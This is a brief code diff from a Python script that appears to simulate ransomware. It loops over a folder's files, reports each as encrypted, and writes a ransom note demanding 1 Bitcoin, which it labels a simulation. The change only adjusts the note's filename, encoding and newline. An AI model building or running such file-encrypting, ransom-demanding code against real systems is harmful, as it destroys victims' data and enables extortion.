@@ -32,11 +32,11 @@ for filename in os.listdir(folder):
         print(f"Encrypted: {filename}")
 
 # Create ransom note
-with open("READ_ME.txt", "wb") as note:
+with open("README.txt", "w", encoding="utf-8", newline="\n") as note:
     note.write(
         "⚠️ Your files have been encrypted!\n"
         "To recover your data, pay 1 Bitcoin.\n"
-        "This is a simulation."
+        "This is a simulation.\n"
     )
 
 print("\nAll files encrypted. Ransom note created.")
